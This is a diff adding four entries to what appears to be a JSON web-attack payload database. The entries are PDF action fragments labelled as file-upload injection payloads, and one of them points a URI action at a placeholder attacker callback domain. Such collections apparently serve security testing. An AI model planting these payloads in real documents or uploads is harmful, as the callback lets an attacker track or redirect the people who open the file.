@@ -669,5 +669,49 @@
       "expected_status_code": 200,
       "success_regex": ""
     }
+  },
+  {
+    "payload_id": "OWP-474845",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/S /URI",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474846",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/URI (http://[ATTACKER.DOMAIN.TLD]/callback)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474855",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/S /GoToR",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474856",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/D [0 /Fit]",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
   }
 ]
